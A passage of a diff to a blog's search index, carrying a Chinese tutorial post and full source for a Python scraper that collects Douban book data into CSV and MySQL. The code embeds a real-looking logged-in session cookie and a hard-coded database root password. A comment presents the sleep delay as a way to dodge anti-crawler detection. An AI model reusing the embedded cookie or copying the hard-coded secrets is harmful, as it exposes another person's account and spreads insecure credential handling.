class="params">self,page,tag</span>):</span><br><span class="line">        <span class="variable language_">self</span>.page=page*<span class="number">20</span></span><br><span class="line">        <span class="variable language_">self</span>.tag=tag</span><br><span class="line">        <span class="variable language_">self</span>.url=<span class="string">f&quot;https://book.douban.com/tag/<span class="subst">&#123;self.tag&#125;</span>?start=<span class="subst">&#123;self.page&#125;</span>&amp;type=T&quot;</span></span><br><span class="line">        <span class="variable language_">self</span>.headers = &#123;</span><br><span class="line">            <span class="string">&#x27;Host&#x27;</span>: <span class="string">&#x27;book.douban.com&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;User-Agent&#x27;</span>: <span class="string">&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Accept&#x27;</span>: <span class="string">&#x27;text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Accept-Language&#x27;</span>: <span class="string">&#x27;zh-CN,zh;q=0.9,en;q=0.8&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Connection&#x27;</span>: <span class="string">&#x27;keep-alive&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Referer&#x27;</span>: <span class="string">&#x27;https://book.douban.com/tag/&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Cache-Control&#x27;</span>: <span class="string">&#x27;max-age=0&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;cookie&#x27;</span>:<span class="string">&#x27;bid=Cd8aG6FKDYM; _vwo_uuid_v2=D697E510D4963B643F816125CE52A87EA|d0a2a804f89c858482dcd73706529ff7; _pk_id.100001.3ac3=6738a9674717d69b.1750754636.; __yadk_uid=V4gvX8vwQveX2ZOOr2SkQbbjK47buWzx; dbcl2=&quot;289542484:ynYE5qHg9kg&quot;; push_noty_num=0; push_doumail_num=0; ct=y; __utmv=30149280.28954; ll=&quot;118137&quot;; ck=ZOht; ap_v=0,6.0; _pk_ref.100001.3ac3=%5B%22%22%2C%22%22%2C1750813492%2C%22https%3A%2F%2Fcn.bing.com%2F%22%5D; _pk_ses.100001.3ac3=1; __utma=30149280.1340771599.1750754635.1750767699.1750813493.4; __utmc=30149280; __utmz=30149280.1750813493.4.2.utmcsr=cn.bing.com|utmccn=(referral)|utmcmd=referral|utmcct=/; __utmt_douban=1; __utma=81379588.1482404396.1750754635.1750767699.1750813493.4; __utmc=81379588; __utmz=81379588.1750813493.4.2.utmcsr=cn.bing.com|utmccn=(referral)|utmcmd=referral|utmcct=/; __utmt=1; __utmb=30149280.3.10.1750813493; __utmb=81379588.3.10.1750813493&#x27;</span></span><br><span class="line">        &#125;</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">get_detail</span>(<span class="params">self,tag</span>):</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            req = requests.get(<span class="variable language_">self</span>.url, headers=<span class="variable language_">self</span>.headers)</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">&#x27;爬取的页面：&#x27;</span> + <span class="variable language_">self</span>.url)</span><br><span class="line">            req_xpath = etree.HTML(req.text)</span><br><span class="line">            li_xpath = req_xpath.xpath(<span class="string">&#x27;//ul[@class=&quot;subject-list&quot;]/li/div[@class=&quot;info&quot;]/h2/a/@href&#x27;</span>)</span><br><span class="line">            href = []  <span class="comment"># 详情链接</span></span><br><span class="line">            <span class="keyword">for</span> i <span class="keyword">in</span> li_xpath:</span><br><span class="line">                href.append(i)</span><br><span class="line"></span><br><span class="line">            <span class="keyword">for</span> i <span class="keyword">in</span> href:</span><br><span class="line">                req_detail = requests.get(i, headers=<span class="variable language_">self</span>.headers)</span><br><span class="line">                req_detailxpath = etree.HTML(req_detail.text)</span><br><span class="line"></span><br><span class="line">                title = req_detailxpath.xpath(<span class="string">&#x27;//span[@property=&quot;v:itemreviewed&quot;]/text()&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                <span class="comment"># / text()：提取所选 &lt; span &gt; 标签内部的文本内容</span></span><br><span class="line">                author = req_detailxpath.xpath(<span class="string">&#x27;//div[@id=&quot;info&quot;]/span[1]/a/text()&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                cover = req_detailxpath.xpath(<span class="string">&#x27;//img[@rel=&quot;v:photo&quot;]/@src&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                info_text = <span class="string">&#x27;&#x27;</span>.join(req_detailxpath.xpath(<span class="string">&#x27;//div[@id=&quot;info&quot;]/text()&#x27;</span>))</span><br><span class="line">                year_match = re.search(<span class="string">r&#x27;(\d&#123;4&#125;-\d&#123;1,2&#125;)&#x27;</span>, info_text)</span><br><span class="line">                year = year_match.group(<span class="number">1</span>) <span class="keyword">if</span> year_match <span class="keyword">else</span> <span class="string">&quot;未知年份&quot;</span></span><br><span class="line"></span><br><span class="line">                <span class="comment"># 安全获取价格 - 更健壮的正则表达式</span></span><br><span class="line">                price_match = re.search(<span class="string">r&#x27;(\d+)\.\d+元?&#x27;</span>, info_text)</span><br><span class="line">                price = price_match.group(<span class="number">1</span>) <span class="keyword">if</span> price_match <span class="keyword">else</span> <span class="string">&quot;0&quot;</span></span><br><span class="line">                <span class="comment"># 评分</span></span><br><span class="line">                rate_match = req_detailxpath.xpath(<span class="string">&#x27;//strong[@property=&quot;v:average&quot;]/text()&#x27;</span>)[<span class="number">0</span>].strip()</span><br><span class="line">                rate = rate_match <span class="keyword">if</span> rate_match <span class="keyword">else</span> <span class="string">&quot;无&quot;</span></span><br><span class="line">                comment = []</span><br><span class="line">                <span class="keyword">for</span> path <span class="keyword">in</span> req_detailxpath.xpath(<span class="string">&#x27;//ul/li[@class=&quot;comment-item&quot;]&#x27;</span>):</span><br><span class="line">                    comment_content = path.xpath(<span class="string">&#x27;.//p[@class=&quot;comment-content&quot;]/span[1]/text()&#x27;</span>)</span><br><span class="line">                    <span class="comment"># // 表示任意深度的后代节点</span></span><br><span class="line">                    comment_time = path.xpath(<span class="string">&#x27;.//span[@class=&quot;comment-info&quot;]//a[@class=&quot;comment-time&quot;]/text()&#x27;</span>)</span><br><span class="line"></span><br><span class="line">                    comment.append(&#123;</span><br><span class="line">                        <span class="string">&quot;comment_time&quot;</span>: comment_time,</span><br><span class="line">                        <span class="string">&quot;comment_content&quot;</span>: comment_content</span><br><span class="line">                    &#125;)</span><br><span class="line">                comment = json.dumps(comment)</span><br><span class="line">                <span class="variable language_">self</span>.write_to_csv([tag,title, author, year, cover, rate, price, comment])</span><br><span class="line">                <span class="built_in">print</span>( &#123;</span><br><span class="line">                    <span class="string">&#x27;tag&#x27;</span>:tag <span class="keyword">if</span> tag <span class="keyword">else</span> <span class="string">&quot;未知标签&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;title&#x27;</span>: title <span class="keyword">if</span> title <span class="keyword">else</span> <span class="string">&quot;未知题目&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;author&#x27;</span>: author <span class="keyword">if</span> author <span class="keyword">else</span> <span class="string">&quot;未知作者&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;year&#x27;</span>: year <span class="keyword">if</span> year <span class="keyword">else</span> <span class="string">&quot;未知年份&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;cover&#x27;</span>: cover <span class="keyword">if</span> cover <span class="keyword">else</span> <span class="string">&quot;未知封面&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;rate&#x27;</span>: rate <span class="keyword">if</span> rate <span class="keyword">else</span> <span class="string">&quot;未知评分&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;price&#x27;</span>: price <span class="keyword">if</span> price <span class="keyword">else</span> <span class="string">&quot;未知价格&quot;</span>,</span><br><span class="line">                    <span class="string">&#x27;comment&#x27;</span>: comment <span class="keyword">if</span> comment <span class="keyword">else</span> <span class="string">&quot;未知评论&quot;</span></span><br><span class="line">                &#125;)</span><br><span class="line">        <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;爬取失败：<span class="subst">&#123;e&#125;</span>&quot;</span>)</span><br><span class="line">            <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># GEI后就存csv,然后存到数据库</span></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">write_to_csv</span>(<span class="params">self,data</span>):</span><br><span class="line">        <span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;./temp.csv&#x27;</span>,<span class="string">&#x27;a&#x27;</span>,newline=<span class="string">&#x27;&#x27;</span>,encoding=<span class="string">&#x27;utf-8&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">            writer=csv.writer(f)</span><br><span class="line">            writer.writerow(data)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">csv_init</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">not</span> os.path.exists(<span class="string">&#x27;./temp.csv&#x27;</span>):</span><br><span class="line">            <span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;./temp.csv&#x27;</span>,<span class="string">&#x27;a&#x27;</span>,newline=<span class="string">&#x27;&#x27;</span>,encoding=<span class="string">&#x27;utf-8&#x27;</span>)<span class="keyword">as</span> f:</span><br><span class="line">                writer=csv.writer(f)</span><br><span class="line">                writer.writerow([<span class="string">&#x27;tag&#x27;</span>,<span class="string">&#x27;title&#x27;</span>,<span class="string">&#x27;author&#x27;</span>,<span class="string">&#x27;year&#x27;</span>,<span class="string">&#x27;cover&#x27;</span>,<span class="string">&#x27;rate&#x27;</span>,<span class="string">&#x27;price&#x27;</span>,<span class="string">&#x27;comment&#x27;</span>])</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">data</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="variable language_">self</span>.conn = pymysql.connect(host=<span class="string">&#x27;127.0.0.1&#x27;</span>, user=<span class="string">&#x27;root&#x27;</span>, passwd=<span class="string">&#x27;1111&#x27;</span>, port=<span class="number">3306</span>, database=<span class="string">&#x27;spider&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">write_to_database</span>(<span class="params">self,csv</span>):</span><br><span class="line">        df = pd.read_csv(csv)</span><br><span class="line">        df = df.where(df.notnull(), <span class="literal">None</span>)</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            <span class="keyword">with</span> <span class="variable language_">self</span>.conn.cursor() <span class="keyword">as</span> cursor:</span><br><span class="line">                insert_sql = <span class="string">&quot;insert into book(tag,title,author,year,cover,rate,price,comment) &quot;</span> \</span><br><span class="line">                             <span class="string">&quot;values (%(tag)s,%(title)s, %(author)s, %(year)s, %(cover)s, %(rate)s, %(price)s, %(comment)s)&quot;</span></span><br><span class="line">                insert_data = []</span><br><span class="line">                <span class="keyword">for</span> _, row <span class="keyword">in</span> df.iterrows():</span><br><span class="line">                    <span class="comment"># if pd.isna(row[&#x27;tag&#x27;]|row[&#x27;title&#x27;]|row[&#x27;author&#x27;]|row[&#x27;year&#x27;]|row[&#x27;cover&#x27;]|row[&#x27;rate&#x27;]|row[&#x27;price&#x27;]|row[&#x27;comment&#x27;]):</span></span><br><span class="line">                        <span class="comment"># 处理缺失值</span></span><br><span class="line">                        <span class="comment"># insert_data.append(None)</span></span><br><span class="line">                    insert_data.append(&#123;</span><br><span class="line">                        <span class="string">&#x27;tag&#x27;</span>: row[<span class="string">&#x27;tag&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;tag&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;title&#x27;</span>: row[<span class="string">&#x27;title&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;title&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;author&#x27;</span>: row[<span class="string">&#x27;author&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;author&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;year&#x27;</span>: row[<span class="string">&#x27;year&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;year&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;cover&#x27;</span>: row[<span class="string">&#x27;cover&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;cover&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;rate&#x27;</span>: row[<span class="string">&#x27;rate&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;rate&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;price&#x27;</span>: row[<span class="string">&#x27;price&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;price&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span>,</span><br><span class="line">                        <span class="string">&#x27;comment&#x27;</span>: row[<span class="string">&#x27;comment&#x27;</span>] <span class="keyword">if</span> row[<span class="string">&#x27;comment&#x27;</span>] <span class="keyword">else</span> <span class="literal">None</span></span><br><span class="line">                    &#125;)</span><br><span class="line"></span><br><span class="line">                batch_size = <span class="number">40</span></span><br><span class="line">                total_rows = <span class="built_in">len</span>(insert_data)</span><br><span class="line"></span><br><span class="line">                <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, total_rows, batch_size):</span><br><span class="line">                    batch = insert_data[i:i + batch_size]</span><br><span class="line">                    cursor.executemany(insert_sql, batch)</span><br><span class="line">                    <span class="variable language_">self</span>.conn.commit()</span><br><span class="line">                <span class="variable language_">self</span>.conn.commit()</span><br><span class="line">        <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;数据库错误：<span class="subst">&#123;e&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__==<span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    newspider=spider(<span class="number">0</span>,<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">    tags = [<span class="string">&#x27;小说&#x27;</span>, <span class="string">&#x27;文学&#x27;</span>]</span><br><span class="line">    page=<span class="number">2</span></span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> tags:</span><br><span class="line">        time.sleep(<span class="number">10</span>)  <span class="comment"># 每爬取一段时间数据休息 30 s， 防止被爬虫系统检测到</span></span><br><span class="line">        <span class="keyword">for</span> j <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>,page+<span class="number">1</span>):</span><br><span class="line">            newspider=spider(j,i)</span><br><span class="line">            newspider.csv_init()</span><br><span class="line">            newspider.get_detail(i)</span><br><span class="line">    db=data()</span><br><span class="line">    db.write_to_database(<span class="string">&#x27;./temp.csv&#x27;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="comment"># CREATE TABLE IF NOT EXISTS book (</span></span><br><span class="line"><span class="comment"># b_id  int(10) AUTO_INCREMENT PRIMARY KEY,</span></span><br><span class="line"><span class="comment">#                     tag VARCHAR(20),</span></span><br><span class="line"><span class="comment">#                     title VARCHAR(200),</span></span><br><span class="line"><span class="comment">#                     author VARCHAR(100),</span></span><br><span class="line"><span class="comment">#                     year CHAR(10),</span></span><br><span class="line"><span class="comment">#                     cover VARCHAR(300),</span></span><br><span class="line"><span class="comment">#                     rate FLOAT,</span></span><br><span class="line"><span class="comment">#                     price VARCHAR(20),</span></span><br><span class="line"><span class="comment">#                     comment JSON,</span></span><br><span class="line"><span class="comment">#                     crawl_time TIMESTAMP DEFAULT CURRENT_TIMESTAMP</span></span><br><span class="line"><span class="comment">#                 ) ENGINE=InnoDB DEFAULT CHARSET=utf8mb4</span></span><br><span class="line"><span class="comment"># delete from book;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>学的b站视频：</p>
+<p><a href="https://www.bilibili.com/video/BV1ta1yYfEis/?buvid=XXE052DEF87809FC60A50A244DE5EFCCF7B29&is_story_h5=false&mid=Dz9tedHPLI0nxRpU5K2V9g==&p=8&plat_id=168&share_from=ugc&share_medium=android&share_plat=android&share_session_id=e230cb0a-a5f4-441c-8c32-d0712aec35c2&share_source=WEIXIN&share_tag=s_i&spmid=main.my-history-search-result.option-more.0&timestamp=1750752022&unique_k=c1vPdbt&up_id=384650805&vd_source=a3d4488494e8456375bd6d1e86850642">https://www.bilibili.com/video/BV1ta1yYfEis/?buvid=XXE052DEF87809FC60A50A244DE5EFCCF7B29&amp;is_story_h5=false&amp;mid=Dz9tedHPLI0nxRpU5K2V9g%3D%3D&amp;p=8&amp;plat_id=168&amp;share_from=ugc&amp;share_medium=android&amp;share_plat=android&amp;share_session_id=e230cb0a-a5f4-441c-8c32-d0712aec35c2&amp;share_source=WEIXIN&amp;share_tag=s_i&amp;spmid=main.my-history-search-result.option-more.0&amp;timestamp=1750752022&amp;unique_k=c1vPdbt&amp;up_id=384650805&amp;vd_source=a3d4488494e8456375bd6d1e86850642</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>爬虫</tag>
       </tags>
   </entry>
   <entry>
@@ -2604,44 +2642,6 @@
       </categories>
       <tags>
         <tag>风华绝代</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>豆瓣图书爬虫学习笔记</title>
-    <url>/2025/07/11/%E8%B1%86%E7%93%A3%E5%9B%BE%E4%B9%A6%E7%88%AC%E8%99%AB%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/</url>
-    <content><![CDATA[<h1 id="豆瓣图书爬虫学习笔记（附源码）"><a href="#豆瓣图书爬虫学习笔记（附源码）" class="headerlink" title="豆瓣图书爬虫学习笔记（附源码）"></a>豆瓣图书爬虫学习笔记（附源码）</h1><p>从豆瓣图书按标签分类爬取图书信息，保存到CSV文件并存储到MySQL数据库。</p>
-<h2 id="依赖"><a href="#依赖" class="headerlink" title="依赖"></a>依赖</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"><span class="keyword">import</span> os</span><br><span class="line"><span class="keyword">import</span> time</span><br><span class="line"><span class="keyword">import</span> pandas <span class="keyword">as</span> pd  <span class="comment"># 数据处理</span></span><br><span class="line"><span class="keyword">import</span> pymysql       <span class="comment"># MySQL操作</span></span><br><span class="line"><span class="keyword">import</span> requests      <span class="comment"># HTTP请求</span></span><br><span class="line"><span class="keyword">import</span> re            <span class="comment"># 正则表达式</span></span><br><span class="line"><span class="keyword">from</span> lxml <span class="keyword">import</span> etree  <span class="comment"># XML/HTML解析</span></span><br></pre></td></tr></table></figure>
-
-<h2 id="Spider类"><a href="#Spider类" class="headerlink" title="Spider类"></a>Spider类</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">spider</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self, page, tag</span>):</span><br><span class="line">        <span class="comment"># 构造目标URL: https://book.douban.com/tag/&#123;tag&#125;?start=&#123;page&#125;&amp;type=T</span></span><br><span class="line">        <span class="variable language_">self</span>.page = page * <span class="number">20</span></span><br><span class="line">        <span class="variable language_">self</span>.tag = tag</span><br><span class="line">        <span class="variable language_">self</span>.url = <span class="string">f&quot;https://book.douban.com/tag/<span class="subst">&#123;self.tag&#125;</span>?start=<span class="subst">&#123;self.page&#125;</span>&amp;type=T&quot;</span></span><br><span class="line">        <span class="variable language_">self</span>.headers = &#123;...&#125;  <span class="comment"># 包含cookie的请求头</span></span><br></pre></td></tr></table></figure>
-
-<p>对每个详情页解析:</p>
-<ul>
-<li>标题：<code>//span[@property=&quot;v:itemreviewed&quot;]/text()</code></li>
-<li>作者：<code>//div[@id=&quot;info&quot;]/span[1]/a/text()</code></li>
-<li>封面：<code>//img[@rel=&quot;v:photo&quot;]/@src</code></li>
-<li>出版年份：使用正则<code>(\d&#123;4&#125;-\d&#123;1,2&#125;)</code></li>
-<li>价格：正则匹配<code>(\d+)\.\d+元?</code></li>
-<li>评分：<code>//strong[@property=&quot;v:average&quot;]/text()</code></li>
-<li>评论：JSON格式存储评论时间和内容</li>
-</ul>
-<hr>
-<h2 id="Data类-数据库操作"><a href="#Data类-数据库操作" class="headerlink" title="Data类 - 数据库操作"></a>Data类 - 数据库操作</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">class</span> <span class="title class_">data</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self</span>):</span><br><span class="line">        <span class="comment"># MySQL连接配置</span></span><br><span class="line">        <span class="variable language_">self</span>.conn = pymysql.connect(</span><br><span class="line">            host=<span class="string">&#x27;127.0.0.1&#x27;</span>,</span><br><span class="line">            user=<span class="string">&#x27;root&#x27;</span>,</span><br><span class="line">            password=<span class="string">&#x27;1111&#x27;</span>,</span><br><span class="line">            database=<span class="string">&#x27;spider&#x27;</span></span><br><span class="line">        )</span><br></pre></td></tr></table></figure>
-
-<h2 id="主程序流程"><a href="#主程序流程" class="headerlink" title="主程序流程"></a>主程序流程</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> __name__==<span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    tags = [<span class="string">&#x27;小说&#x27;</span>, <span class="string">&#x27;文学&#x27;</span>]  <span class="comment"># 目标标签</span></span><br><span class="line">    page = <span class="number">2</span>               <span class="comment"># 每个标签爬取2页</span></span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 创建爬虫实例</span></span><br><span class="line">    newspider = spider(<span class="number">0</span>,<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 分标签分页爬取</span></span><br><span class="line">    <span class="keyword">for</span> tag <span class="keyword">in</span> tags:</span><br><span class="line">        time.sleep(<span class="number">10</span>)  <span class="comment"># 防封策略</span></span><br><span class="line">        <span class="keyword">for</span> page_num <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">0</span>, page+<span class="number">1</span>):</span><br><span class="line">            spider_ins = spider(page_num, tag)</span><br><span class="line">            spider_ins.csv_init()</span><br><span class="line">            spider_ins.get_detail(tag)</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 写入数据库</span></span><br><span class="line">    db = data()</span><br><span class="line">    db.write_to_database(<span class="string">&#x27;./temp.csv&#x27;</span>)</span><br></pre></td></tr></table></figure>
-
-<hr>
-<h2 id="数据库设计"><a href="#数据库设计" class="headerlink" title="数据库设计"></a>数据库设计</h2><figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">CREATE TABLE</span> IF <span class="keyword">NOT</span> <span class="keyword">EXISTS</span> book (</span><br><span class="line">    b_id <span class="type">INT</span>(<span class="number">10</span>) AUTO_INCREMENT <span class="keyword">PRIMARY KEY</span>,</span><br><span class="line">    tag <span class="type">VARCHAR</span>(<span class="number">20</span>),</span><br><span class="line">    title <span class="type">VARCHAR</span>(<span class="number">200</span>),</span><br><span class="line">    author <span class="type">VARCHAR</span>(<span class="number">100</span>),</span><br><span class="line">    <span class="keyword">year</span> <span class="type">CHAR</span>(<span class="number">10</span>),</span><br><span class="line">    cover <span class="type">VARCHAR</span>(<span class="number">300</span>),</span><br><span class="line">    rate <span class="type">FLOAT</span>,</span><br><span class="line">    price <span class="type">VARCHAR</span>(<span class="number">20</span>),</span><br><span class="line">    comment JSON,  <span class="comment">-- 存储JSON格式评论数据</span></span><br><span class="line">    crawl_time <span class="type">TIMESTAMP</span> <span class="keyword">DEFAULT</span> <span class="built_in">CURRENT_TIMESTAMP</span></span><br><span class="line">) ENGINE<span class="operator">=</span>InnoDB <span class="keyword">DEFAULT</span> CHARSET<span class="operator">=</span>utf8mb4;</span><br></pre></td></tr></table></figure>
-
-<h2 id="详细代码"><a href="#详细代码" class="headerlink" title="详细代码"></a>详细代码</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"><span class="keyword">import</span> os</span><br><span class="line"><span class="keyword">import</span> time</span><br><span class="line"><span class="keyword">import</span> pandas <span class="keyword">as</span> pd</span><br><span class="line"><span class="keyword">import</span> pymysql</span><br><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">import</span> re</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> lxml <span class="keyword">import</span> etree</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">class</span> <span class="title class_">spider</span>(<span class="title class_ inherited__">object</span>):</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">__init__</span>(<span class="params">self,page,tag</span>):</span><br><span class="line">        <span class="variable language_">self</span>.page=page*<span class="number">20</span></span><br><span class="line">        <span class="variable language_">self</span>.tag=tag</span><br><span class="line">        <span class="variable language_">self</span>.url=<span class="string">f&quot;https://book.douban.com/tag/<span class="subst">&#123;self.tag&#125;</span>?start=<span class="subst">&#123;self.page&#125;</span>&amp;type=T&quot;</span></span><br><span class="line">        <span class="variable language_">self</span>.headers = &#123;</span><br><span class="line">            <span class="string">&#x27;Host&#x27;</span>: <span class="string">&#x27;book.douban.com&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;User-Agent&#x27;</span>: <span class="string">&#x27;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Accept&#x27;</span>: <span class="string">&#x27;text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Accept-Language&#x27;</span>: <span class="string">&#x27;zh-CN,zh;q=0.9,en;q=0.8&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Connection&#x27;</span>: <span class="string">&#x27;keep-alive&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Referer&#x27;</span>: <span class="string">&#x27;https://book.douban.com/tag/&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;Cache-Control&#x27;</span>: <span class="string">&#x27;max-age=0&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;cookie&#x27;</span>:<span class="string">&#x27;bid=Cd8aG6FKDYM; _vwo_uuid_v2=D697E510D4963B643F816125CE52A87EA|d0a2a804f89c858482dcd73706529ff7; _pk_id.100001.3ac3=6738a9674717d69b.1750754636.; __yadk_uid=V4gvX8vwQveX2ZOOr2SkQbbjK47buWzx; dbcl2=&quot;289542484:ynYE5qHg9kg&quot;; push_noty_num=0; push_doumail_num=0; ct=y; __utmv=30149280.28954; ll=&quot;118137&quot;; ck=ZOht; ap_v=0,6.0; _pk_ref.100001.3ac3=%5B%22%22%2C%22%22%2C1750813492%2C%22https%3A%2F%2Fcn.bing.com%2F%22%5D; _pk_ses.100001.3ac3=1; __utma=30149280.1340771599.1750754635.1750767699.1750813493.4; __utmc=30149280; __utmz=30149280.1750813493.4.2.utmcsr=cn.bing.com|utmccn=(referral)|utmcmd=referral|utmcct=/; __utmt_douban=1; __utma=81379588.1482404396.1750754635.1750767699.1750813493.4; __utmc=81379588; __utmz=81379588.1750813493.4.2.utmcsr=cn.bing.com|utmccn=(referral)|utmcmd=referral|utmcct=/; __utmt=1; __utmb=30149280.3.10.1750813493; __utmb=81379588.3.10.1750813493&#x27;</span></span><br><span class="line">        &#125;</span><br><span class="line">    <span class="keyword">def</span> <span class="title function_">get_detail</span>(<span class="params">self,tag</span>):</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            req = requests.get(<span class="variable language_">self</span>.url, headers=<span class="variable language_">self</span>.headers)</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">&#x27;爬取的页面：&#x27;</span> + <span class="variable language_">self</span>.url)</span><br><span class="line">            req_xpath = etree.HTML(req.text)</span><br><span class="line">            li_xpath = req_xpath.xpath(<span class="string">&#x27;//ul[@class=&quot;subject-list&quot;]/li/div[@class=&quot;info&quot;]/h2/a/@href&#x27;</span>)</span><br><span class="line">            href = []  <span class="comment"># 详情链接</span></span><br><span class="line">            <span class="keyword">for</span> i <span class="keyword">in</span> li_xpath:</span><br><span class="line">                href.append(i)</span><br><span class="line"></span><br><span class="line">            <span class="keyword">for</span> i <span class="keyword">in</span> href:</span><br><span class="line">                req_detail = requests.get(i, headers=<span class="variable language_">self</span>.headers)</span><br><span class="line">                req_detailxpath = etree.HTML(req_detail.text)</span><br><span class="line"></span><br><span class="line">                title = req_detailxpath.xpath(<span class="string">&#x27;//span[@property=&quot;v:itemreviewed&quot;]/text()&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                <span class="comment"># / text()：提取所选 &lt; span &gt; 标签内部的文本内容</span></span><br><span class="line">                author = req_detailxpath.xpath(<span class="string">&#x27;//div[@id=&quot;info&quot;]/span[1]/a/text()&#x27;</span>)[<span class="number">0</span>]</span><br><span class="line">                cover 